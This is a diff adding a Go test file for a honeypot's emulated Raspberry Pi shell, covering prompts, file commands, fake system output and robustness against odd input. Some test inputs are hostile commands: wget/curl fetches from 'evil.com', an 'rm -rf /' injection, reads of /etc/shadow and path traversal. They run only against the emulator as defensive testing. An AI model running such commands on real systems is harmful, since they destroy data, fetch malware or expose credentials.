@@ -1,0 +1,486 @@
+package session
+
+import (
+	"honeypot/models"
+	"strings"
+	"testing"
+	"testing/fstest"
+)
+
+// testFS builds a minimal virtual filesystem for testing.
+func testFS() *models.FSEntry {
+	// Use an in-memory fstest.MapFS to provide embedded content.
+	embedFS := fstest.MapFS{
+		"rootfs/etc/hostname":  &fstest.MapFile{Data: []byte("raspberrypi\n")},
+		"rootfs/etc/passwd":    &fstest.MapFile{Data: []byte("root:x:0:0:root:/root:/bin/bash\n")},
+		"rootfs/etc/shadow":    &fstest.MapFile{Data: []byte("root:$6$secret:19000:0:99999:7:::\n")},
+		"rootfs/root/.bashrc":  &fstest.MapFile{Data: []byte("# ~/.bashrc\nPS1='$ '\n")},
+		"rootfs/root/.profile": &fstest.MapFile{Data: []byte("# ~/.profile\n")},
+	}
+	return models.BuildFS(embedFS)
+}
+
+func newState() *ShellState {
+	return &ShellState{
+		CWD:  "/root",
+		FS:   testFS(),
+		User: "root",
+	}
+}
+
+// --- Prompt Tests ---
+
+func TestPromptRoot(t *testing.T) {
+	s := &ShellState{CWD: "/root", User: "root"}
+	if got := s.Prompt(); got != "root@raspberrypi:~# " {
+		t.Errorf("Prompt() = %q, want %q", got, "root@raspberrypi:~# ")
+	}
+}
+
+func TestPromptSubdir(t *testing.T) {
+	s := &ShellState{CWD: "/root/Documents", User: "root"}
+	if got := s.Prompt(); got != "root@raspberrypi:~/Documents# " {
+		t.Errorf("Prompt() = %q, want %q", got, "root@raspberrypi:~/Documents# ")
+	}
+}
+
+func TestPromptNonHome(t *testing.T) {
+	s := &ShellState{CWD: "/etc", User: "root"}
+	if got := s.Prompt(); got != "root@raspberrypi:/etc# " {
+		t.Errorf("Prompt() = %q, want %q", got, "root@raspberrypi:/etc# ")
+	}
+}
+
+// --- Execute Tests ---
+
+func TestExecuteEmptyLine(t *testing.T) {
+	s := newState()
+	if out := Execute("", s); out != "" {
+		t.Errorf("Execute empty = %q", out)
+	}
+	if out := Execute("   ", s); out != "" {
+		t.Errorf("Execute whitespace = %q", out)
+	}
+}
+
+func TestExecuteUnknownCommand(t *testing.T) {
+	s := newState()
+	out := Execute("nonexistent", s)
+	if !strings.Contains(out, "command not found") {
+		t.Errorf("unknown command: %q", out)
+	}
+}
+
+func TestCdAndPwd(t *testing.T) {
+	s := newState()
+
+	Execute("cd /etc", s)
+	if s.CWD != "/etc" {
+		t.Errorf("CWD after cd /etc = %q", s.CWD)
+	}
+
+	out := Execute("pwd", s)
+	if out != "/etc" {
+		t.Errorf("pwd = %q", out)
+	}
+
+	// cd with no args goes to /root
+	Execute("cd", s)
+	if s.CWD != "/root" {
+		t.Errorf("CWD after cd (no args) = %q", s.CWD)
+	}
+
+	// cd ~ goes to /root
+	Execute("cd /etc", s)
+	Execute("cd ~", s)
+	if s.CWD != "/root" {
+		t.Errorf("CWD after cd ~ = %q", s.CWD)
+	}
+}
+
+func TestCdNonexistent(t *testing.T) {
+	s := newState()
+	out := Execute("cd /nonexistent", s)
+	if !strings.Contains(out, "No such file or directory") {
+		t.Errorf("cd nonexistent: %q", out)
+	}
+	if s.CWD != "/root" {
+		t.Errorf("CWD changed on failed cd: %q", s.CWD)
+	}
+}
+
+func TestCdToFile(t *testing.T) {
+	s := newState()
+	out := Execute("cd /etc/hostname", s)
+	if !strings.Contains(out, "Not a directory") {
+		t.Errorf("cd to file: %q", out)
+	}
+}
+
+func TestCatFile(t *testing.T) {
+	s := newState()
+	out := Execute("cat /etc/hostname", s)
+	if !strings.Contains(out, "raspberrypi") {
+		t.Errorf("cat /etc/hostname: %q", out)
+	}
+}
+
+func TestCatNonexistent(t *testing.T) {
+	s := newState()
+	out := Execute("cat /etc/doesnotexist", s)
+	if !strings.Contains(out, "No such file or directory") {
+		t.Errorf("cat nonexistent: %q", out)
+	}
+}
+
+func TestCatDirectory(t *testing.T) {
+	s := newState()
+	out := Execute("cat /etc", s)
+	if !strings.Contains(out, "Is a directory") {
+		t.Errorf("cat dir: %q", out)
+	}
+}
+
+func TestCatRelativePath(t *testing.T) {
+	s := newState()
+	Execute("cd /etc", s)
+	out := Execute("cat hostname", s)
+	if !strings.Contains(out, "raspberrypi") {
+		t.Errorf("cat relative: %q", out)
+	}
+}
+
+func TestCatMultipleFiles(t *testing.T) {
+	s := newState()
+	out := Execute("cat /etc/hostname /etc/passwd", s)
+	if !strings.Contains(out, "raspberrypi") || !strings.Contains(out, "root:x:0:0") {
+		t.Errorf("cat multiple files: %q", out)
+	}
+}
+
+func TestCatNoArgs(t *testing.T) {
+	s := newState()
+	out := Execute("cat", s)
+	if out != "" {
+		t.Errorf("cat no args: %q", out)
+	}
+}
+
+func TestLsDirectory(t *testing.T) {
+	s := newState()
+	out := Execute("ls /etc", s)
+	if !strings.Contains(out, "hostname") || !strings.Contains(out, "passwd") {
+		t.Errorf("ls /etc: %q", out)
+	}
+}
+
+func TestLsNonexistent(t *testing.T) {
+	s := newState()
+	out := Execute("ls /nonexistent", s)
+	if !strings.Contains(out, "No such file or directory") {
+		t.Errorf("ls nonexistent: %q", out)
+	}
+}
+
+func TestLsLongFormat(t *testing.T) {
+	s := newState()
+	out := Execute("ls -l /etc", s)
+	if !strings.Contains(out, "total") {
+		t.Errorf("ls -l missing total: %q", out)
+	}
+	if !strings.Contains(out, "hostname") {
+		t.Errorf("ls -l missing hostname: %q", out)
+	}
+}
+
+func TestLsShowAll(t *testing.T) {
+	s := newState()
+	// /root has .bashrc
+	out := Execute("ls -a /root", s)
+	if !strings.Contains(out, ".bashrc") {
+		t.Errorf("ls -a /root missing .bashrc: %q", out)
+	}
+}
+
+func TestLsRoot(t *testing.T) {
+	s := newState()
+	out := Execute("ls /", s)
+	if !strings.Contains(out, "etc") || !strings.Contains(out, "root") {
+		t.Errorf("ls / missing entries: %q", out)
+	}
+}
+
+func TestLsCWD(t *testing.T) {
+	s := newState()
+	Execute("cd /etc", s)
+	out := Execute("ls", s)
+	if !strings.Contains(out, "hostname") {
+		t.Errorf("ls in /etc: %q", out)
+	}
+}
+
+// --- Static Command Tests ---
+
+func TestStaticCommands(t *testing.T) {
+	s := newState()
+	tests := []struct {
+		cmd      string
+		contains string
+	}{
+		{"whoami", "root"},
+		{"id", "uid=0(root)"},
+		{"hostname", "raspberrypi"},
+		{"arch", "aarch64"},
+		{"uname", "Linux"},
+		{"uname -a", "aarch64"},
+		{"uname -r", "6.1.0"},
+		{"uname -m", "aarch64"},
+		{"uname -n", "raspberrypi"},
+		{"date", "2026"},
+		{"uptime", "up 71 days"},
+		{"ps", "systemd"},
+		{"ps aux", "sshd"},
+		{"free", "Mem:"},
+		{"df", "/dev/mmcblk0p2"},
+		{"lscpu", "Cortex-A72"},
+		{"lsblk", "mmcblk0"},
+		{"ifconfig", "eth0"},
+		{"ip a", "192.168.1.42"},
+		{"ip route", "default via"},
+		{"ip link", "loopback"},
+		{"history", "apt update"},
+		{"vcgencmd measure_temp", "48.3"},
+		{"vcgencmd get_throttled", "0x0"},
+		{"w", "WHAT"},
+		{"env", "SHELL=/bin/bash"},
+		{"echo hello world", "hello world"},
+	}
+
+	for _, tt := range tests {
+		out := Execute(tt.cmd, s)
+		if !strings.Contains(out, tt.contains) {
+			t.Errorf("Execute(%q) = %q, want substring %q", tt.cmd, out, tt.contains)
+		}
+	}
+}
+
+// --- Read-only Commands ---
+
+func TestReadOnlyCommands(t *testing.T) {
+	s := newState()
+	cmds := []string{"mkdir foo", "touch bar", "rm baz", "rmdir qux", "mv a b", "cp a b"}
+	for _, cmd := range cmds {
+		out := Execute(cmd, s)
+		if !strings.Contains(out, "Read-only file system") {
+			t.Errorf("%s: %q", cmd, out)
+		}
+	}
+}
+
+// --- Network Command Tests ---
+
+func TestWgetCurl(t *testing.T) {
+	s := newState()
+	out := Execute("wget http://evil.com/malware", s)
+	if !strings.Contains(out, "unable to resolve") {
+		t.Errorf("wget: %q", out)
+	}
+
+	out = Execute("curl http://evil.com", s)
+	if !strings.Contains(out, "Could not resolve") {
+		t.Errorf("curl: %q", out)
+	}
+}
+
+// --- Buffer Overflow & Special Character Tests ---
+
+func TestExecuteVeryLongCommand(t *testing.T) {
+	s := newState()
+	// 1MB command line — must not panic or hang.
+	longCmd := strings.Repeat("A", 1_000_000)
+	out := Execute(longCmd, s)
+	if !strings.Contains(out, "command not found") {
+		t.Errorf("very long command: %q", out[:100])
+	}
+}
+
+func TestExecuteLongArguments(t *testing.T) {
+	s := newState()
+	// echo with a 100KB argument.
+	longArg := strings.Repeat("B", 100_000)
+	out := Execute("echo "+longArg, s)
+	if out != longArg {
+		t.Errorf("echo long arg length: got %d, want %d", len(out), len(longArg))
+	}
+}
+
+func TestExecuteNullBytes(t *testing.T) {
+	s := newState()
+	out := Execute("echo hello\x00world", s)
+	_ = out // must not panic
+
+	out = Execute("cat /etc/\x00hostname", s)
+	_ = out // must not panic
+}
+
+func TestExecuteUnicodeAndSpecialChars(t *testing.T) {
+	s := newState()
+	specials := []string{
+		"echo \u0000",
+		"echo \u200b\u200c\u200d",
+		"echo \ufeff",
+		"echo 日本語テスト",
+		"echo \xc0\xaf",              // overlong UTF-8
+		"echo \xff\xfe",              // invalid UTF-8
+		"echo $(id)",                 // shell expansion (should be literal)
+		"echo `whoami`",              // backtick expansion (should be literal)
+		"echo ${HOME}",              // variable expansion (should be literal)
+		"echo hello; rm -rf /",      // command injection
+		"echo hello && cat /etc/shadow",
+		"echo hello | grep root",
+		"echo hello > /tmp/evil",
+		"echo hello >> /tmp/evil",
+		"echo hello < /etc/passwd",
+	}
+
+	for _, cmd := range specials {
+		func() {
+			defer func() {
+				if r := recover(); r != nil {
+					t.Errorf("panic on %q: %v", cmd, r)
+				}
+			}()
+			Execute(cmd, s)
+		}()
+	}
+}
+
+func TestCatPathTraversal(t *testing.T) {
+	s := newState()
+	// These should resolve safely within the virtual filesystem.
+	traversals := []string{
+		"cat ../../../../etc/passwd",
+		"cat /etc/../../etc/passwd",
+		"cat /etc/../../../../../../../etc/passwd",
+		"cat /./etc/./hostname",
+	}
+
+	for _, cmd := range traversals {
+		out := Execute(cmd, s)
+		// Should either show the file or "No such file" — never panic.
+		_ = out
+	}
+}
+
+func TestCdPathTraversal(t *testing.T) {
+	s := newState()
+
+	// cd above root should stay at /
+	Execute("cd /", s)
+	Execute("cd ..", s)
+	if s.CWD != "/" {
+		t.Errorf("cd .. from / = %q, want /", s.CWD)
+	}
+
+	Execute("cd ../../..", s)
+	if s.CWD != "/" {
+		t.Errorf("cd ../../.. from / = %q, want /", s.CWD)
+	}
+}
+
+func TestExecuteManySpaces(t *testing.T) {
+	s := newState()
+	// Extra whitespace should be handled gracefully.
+	out := Execute("   ls   /etc   ", s)
+	if !strings.Contains(out, "hostname") {
+		t.Errorf("extra spaces: %q", out)
+	}
+}
+
+func TestExecuteOnlyWhitespace(t *testing.T) {
+	s := newState()
+	out := Execute("   \t  \n  ", s)
+	if out != "" {
+		t.Errorf("whitespace only: %q", out)
+	}
+}
+
+func TestConcurrentExecute(t *testing.T) {
+	// Parallel execution on separate states should not race.
+	done := make(chan struct{}, 100)
+	for i := 0; i < 100; i++ {
+		go func() {
+			defer func() { done <- struct{}{} }()
+			s := newState()
+			Execute("ls /etc", s)
+			Execute("cat /etc/hostname", s)
+			Execute("cd /etc", s)
+			Execute("pwd", s)
+			Execute("whoami", s)
+		}()
+	}
+	for i := 0; i < 100; i++ {
+		<-done
+	}
+}
+
+func TestShadowPermission(t *testing.T) {
+	s := newState()
+	s.User = "pi"
+	out := Execute("cat /etc/shadow", s)
+	if !strings.Contains(out, "Permission denied") {
+		t.Errorf("shadow as non-root: %q", out)
+	}
+
+	s.User = "root"
+	out = Execute("cat /etc/shadow", s)
+	if strings.Contains(out, "Permission denied") {
+		t.Errorf("shadow as root should be allowed: %q", out)
+	}
+}
+
+func TestEnvReflectsCWD(t *testing.T) {
+	s := newState()
+	out := Execute("env", s)
+	if !strings.Contains(out, "PWD=/root") {
+		t.Errorf("env PWD: %q", out)
+	}
+
+	Execute("cd /tmp", s)
+	out = Execute("env", s)
+	if !strings.Contains(out, "PWD=/tmp") {
+		t.Errorf("env PWD after cd: %q", out)
+	}
+}
+
+func TestIpUnknownObject(t *testing.T) {
+	s := newState()
+	out := Execute("ip bogus", s)
+	if !strings.Contains(out, "unknown") {
+		t.Errorf("ip bogus: %q", out)
+	}
+}
+
+func TestVcgencmdUnknown(t *testing.T) {
+	s := newState()
+	out := Execute("vcgencmd bogus_cmd", s)
+	if !strings.Contains(out, "Unknown command") {
+		t.Errorf("vcgencmd unknown: %q", out)
+	}
+}
+
+func TestWgetNoArgs(t *testing.T) {
+	s := newState()
+	out := Execute("wget", s)
+	if !strings.Contains(out, "missing URL") {
+		t.Errorf("wget no args: %q", out)
+	}
+}
+
+func TestCurlNoArgs(t *testing.T) {
+	s := newState()
+	out := Execute("curl", s)
+	if !strings.Contains(out, "try 'curl --help'") {
+		t.Errorf("curl no args: %q", out)
+	}
+}
